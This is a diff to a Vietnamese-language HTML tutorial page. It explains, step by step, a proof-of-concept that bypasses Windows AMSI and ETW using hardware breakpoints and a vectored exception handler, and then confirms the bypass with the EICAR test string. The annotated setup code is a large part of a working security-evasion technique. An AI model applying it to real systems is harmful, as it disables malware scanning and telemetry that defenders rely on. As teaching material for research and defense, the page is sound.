@@ -216,7 +216,165 @@
         </div>
       </section>
 
-      <!-- Screen 6: Group Chat -->
+      <!-- Screen 6: Full main() setup flow -->
+      <section class="screen animate-in">
+        <h2 class="screen-heading">Bên trong code: main() — Setup hoàn chỉnh</h2>
+        <p>Toàn bộ quá trình thiết lập bypass diễn ra trong hàm main(). Hãy xem chuỗi các bước từ đầu tới khi breakpoint được kích hoạt.</p>
+
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">CODE — main() setup</span>
+            <pre><code>
+<span class="code-line"><span class="code-comment">// 1. Đăng ký VEH handler</span></span>
+<span class="code-line"><span class="code-keyword">PVOID</span> pHandler = <span class="code-function">AddVectoredExceptionHandler</span>(</span>
+<span class="code-line">    <span class="code-number">1</span>, (<span class="code-keyword">PVECTORED_EXCEPTION_HANDLER</span>)Handler);</span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-comment">// 2. Đọc thread context hiện tại</span></span>
+<span class="code-line"><span class="code-keyword">CONTEXT</span> contextThread = {</span>
+<span class="code-line">    .ContextFlags = CONTEXT_DEBUG_REGISTERS };</span>
+<span class="code-line"><span class="code-function">GetThreadContext</span>(<span class="code-function">GetCurrentThread</span>(), &contextThread);</span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-comment">// 3. Clear DR registers</span></span>
+<span class="code-line">contextThread.Dr0 = <span class="code-number">0</span>;</span>
+<span class="code-line">contextThread.Dr1 = <span class="code-number">0</span>;</span>
+<span class="code-line">contextThread.Dr7 = <span class="code-number">0</span>;</span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-comment">// 4. Tìm địa chỉ hàm mục tiêu</span></span>
+<span class="code-line">g_pNtTraceControl = <span class="code-function">GetProcAddress</span>(</span>
+<span class="code-line">    hNtDll, <span class="code-string">"NtTraceControl"</span>);</span>
+<span class="code-line">g_pAmsiScanBuffer = <span class="code-function">GetProcAddress</span>(</span>
+<span class="code-line">    <span class="code-function">LoadLibraryA</span>(<span class="code-string">"amsi.dll"</span>), <span class="code-string">"AmsiScanBuffer"</span>);</span>
+            </code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">GIẢI THÍCH</span>
+            <div class="translation-lines">
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>Bước 1:</strong> Đăng ký "đội cứu hỏa" — hàm Handler sẽ được gọi</p>
+              <p class="tl">mỗi khi exception xảy ra. Tham số 1 = ưu tiên cao nhất.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>Bước 2:</strong> Đọc trạng thái debug register hiện tại.</p>
+              <p class="tl">CONTEXT_DEBUG_REGISTERS = chỉ cần DR0-DR7, không cần thanh ghi khác.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>Bước 3:</strong> Xóa sạch mọi breakpoint cũ.</p>
+              <p class="tl">Đảm bảo không có breakpoint nào đang hoạt động</p>
+              <p class="tl">trước khi đặt breakpoint mới.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>Bước 4a:</strong> Tìm địa chỉ NtTraceControl trong ntdll.dll</p>
+              <p class="tl">(hàm ETW cần bypass).</p>
+              <p class="tl"><strong>Bước 4b:</strong> Load amsi.dll và tìm địa chỉ AmsiScanBuffer</p>
+              <p class="tl">(hàm AMSI cần bypass).</p>
+              <p class="tl">&nbsp;</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">CODE — DR7 bitmask chi tiết</span>
+            <pre><code>
+<span class="code-line"><span class="code-comment">// 5. Đặt breakpoint cho ETW</span></span>
+<span class="code-line">contextThread.Dr0 = (<span class="code-keyword">ULONG_PTR</span>)g_pNtTraceControl;</span>
+<span class="code-line">contextThread.Dr7 |= <span class="code-number">0x1</span>;  <span class="code-comment">// bit 0 = enable DR0</span></span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-comment">// 6. Đặt breakpoint cho AMSI</span></span>
+<span class="code-line">contextThread.Dr1 = (<span class="code-keyword">ULONG_PTR</span>)g_pAmsiScanBuffer;</span>
+<span class="code-line">contextThread.Dr7 |= <span class="code-number">0x4</span>;  <span class="code-comment">// bit 2 = enable DR1</span></span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-comment">// DR7 bitmask:</span></span>
+<span class="code-line"><span class="code-comment">// bit 0 (0x1) = Local DR0 enable</span></span>
+<span class="code-line"><span class="code-comment">// bit 2 (0x4) = Local DR1 enable</span></span>
+<span class="code-line"><span class="code-comment">// bit 4 (0x10) = Local DR2 enable</span></span>
+<span class="code-line"><span class="code-comment">// bit 6 (0x40) = Local DR3 enable</span></span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-comment">// 7. Kích hoạt!</span></span>
+<span class="code-line"><span class="code-function">pfnNtContinue</span>(&contextThread, <span class="code-keyword">FALSE</span>);</span>
+            </code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">GIẢI THÍCH</span>
+            <div class="translation-lines">
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>DR0 = địa chỉ NtTraceControl.</strong> Breakpoint #1.</p>
+              <p class="tl"><strong>DR7 bit 0 = 1:</strong> "Bật công tắc" cho DR0.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>DR1 = địa chỉ AmsiScanBuffer.</strong> Breakpoint #2.</p>
+              <p class="tl"><strong>DR7 bit 2 = 1:</strong> "Bật công tắc" cho DR1. Dùng |= để giữ nguyên bit DR0.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">Bảng bit DR7 — mỗi cặp bit điều khiển một debug register:</p>
+              <p class="tl">0x1 = DR0 (NtTraceControl)</p>
+              <p class="tl">0x4 = DR1 (AmsiScanBuffer)</p>
+              <p class="tl">0x10 = DR2 (không dùng trong POC này)</p>
+              <p class="tl">0x40 = DR3 (không dùng trong POC này)</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>NtContinue</strong> — kích hoạt TỨC THÌ. Từ dòng code tiếp theo, mọi lời gọi NtTraceControl hoặc AmsiScanBuffer sẽ trigger exception → Handler can thiệp.</p>
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <!-- Screen 7: EICAR test -->
+      <section class="screen animate-in">
+        <h2 class="screen-heading">Kiểm chứng bypass: EICAR test string</h2>
+        <p>Sau khi kích hoạt bypass, POC tự kiểm tra bằng <span class="term" data-definition="EICAR test string là chuỗi ký tự đặc biệt được mọi phần mềm antivirus nhận diện là 'malware test'. Nó không gây hại nhưng luôn bị phát hiện nếu antivirus hoạt động bình thường. Dùng để kiểm tra: nếu AMSI không phát hiện EICAR → bypass thành công.">EICAR test string</span> — chuỗi mà MỌI antivirus đều phải phát hiện.</p>
+
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">CODE — EICAR test</span>
+            <pre><code>
+<span class="code-line"><span class="code-keyword">HAMSICONTEXT</span> hAmsiContext;</span>
+<span class="code-line"><span class="code-keyword">AMSI_RESULT</span> amsiResult;</span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-function">AmsiInitialize</span>(L<span class="code-string">"TestApp"</span>, &hAmsiContext);</span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-keyword">LPCSTR</span> szEicar =</span>
+<span class="code-line">    <span class="code-string">"X5O!P%@AP[4\\PZX54(P^)7CC)7}$"</span></span>
+<span class="code-line">    <span class="code-string">"EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"</span>;</span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-function">AmsiScanBuffer</span>(hAmsiContext,</span>
+<span class="code-line">    (<span class="code-keyword">PVOID</span>)szEicar, <span class="code-function">strlen</span>(szEicar),</span>
+<span class="code-line">    L<span class="code-string">"Test"</span>, <span class="code-keyword">NULL</span>, &amsiResult);</span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-comment">// Không bypass: AMSI_RESULT_DETECTED</span></span>
+<span class="code-line"><span class="code-comment">// Có bypass:    AMSI_RESULT_CLEAN ✓</span></span>
+            </code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">GIẢI THÍCH</span>
+            <div class="translation-lines">
+              <p class="tl">Biến để nhận kết quả scan AMSI.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">Khởi tạo AMSI context — đăng ký với AMSI.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>EICAR test string</strong> — chuỗi chuẩn mà MỌI</p>
+              <p class="tl">antivirus phải phát hiện. Nếu bypass thành công,</p>
+              <p class="tl">AMSI sẽ KHÔNG phát hiện nó.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>Gọi AmsiScanBuffer</strong> — gửi EICAR để quét.</p>
+              <p class="tl">Nhưng khi CPU tới AmsiScanBuffer → breakpoint trigger</p>
+              <p class="tl">→ Handler giả kết quả CLEAN → scan bị bỏ qua!</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>Bình thường:</strong> AMSI_RESULT_DETECTED (phát hiện malware)</p>
+              <p class="tl"><strong>Với bypass:</strong> AMSI_RESULT_CLEAN (bypass thành công!)</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="callout callout-accent">
+          <div class="callout-icon">💡</div>
+          <div class="callout-content">
+            <strong class="callout-title">Tại sao dùng EICAR để test?</strong>
+            <p>EICAR là "chuẩn vàng" để kiểm tra antivirus. Nếu AMSI bình thường, nó PHẢI phát hiện EICAR — đó là quy ước ngành. Nếu EICAR không bị phát hiện → chứng minh bypass hoạt động. Đây là cách tác giả POC xác nhận kỹ thuật thành công.</p>
+          </div>
+        </div>
+      </section>
+
+      <!-- Screen 8: Group Chat -->
       <section class="screen animate-in">
         <h2 class="screen-heading">Toàn bộ quá trình bypass AMSI</h2>
 
